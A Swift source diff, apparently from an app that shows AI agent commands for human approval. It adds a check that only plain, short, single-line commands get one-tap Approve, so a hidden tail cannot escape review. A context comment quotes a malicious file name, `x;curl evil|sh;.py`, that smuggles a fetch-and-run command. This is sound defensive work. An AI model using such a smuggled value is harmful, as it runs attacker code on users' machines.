@@ -2788,6 +2788,27 @@ struct ToolSafetyContext {
     var workspaceRoots: [String] = []
 }
 
+/// Whether a command is short and plain enough to be read in full in a notification banner, which is what lets a
+/// banner offer one-tap Approve. `String.contains("\n")` is false for "\r\n", CR, U+2028, VT, FF and NEL (it compares
+/// Characters, and CRLF is one), yet the shell treats CR and LF as separators and a banner draws U+2028 as a break: a
+/// short command followed by blank lines or a long run of spaces hides its tail below the fold.
+enum BannerText {
+    static let limit = 100
+    static func isPlainSingleLine(_ text: String, limit: Int = BannerText.limit) -> Bool {
+        guard !text.isEmpty, text.unicodeScalars.count <= limit else { return false }
+        var run = 0
+        for u in text.unicodeScalars {
+            if CharacterSet.controlCharacters.contains(u) || CharacterSet.newlines.contains(u) || u == "\u{2028}" || u == "\u{2029}" { return false }
+            if CharacterSet.whitespaces.contains(u) {
+                if u != " " { return false }   // tab, no-break and em spaces, ideographic space
+                run += 1
+                if run >= 3 { return false }
+            } else { run = 0 }
+        }
+        return true
+    }
+}
+
 /// Quoting for a value placed into a command line the app builds itself. A
 /// file name is attacker-controlled text (`x;curl evil|sh;.py` is a legal name
 /// and an auto-approved workspace write), so it is never interpolated bare.
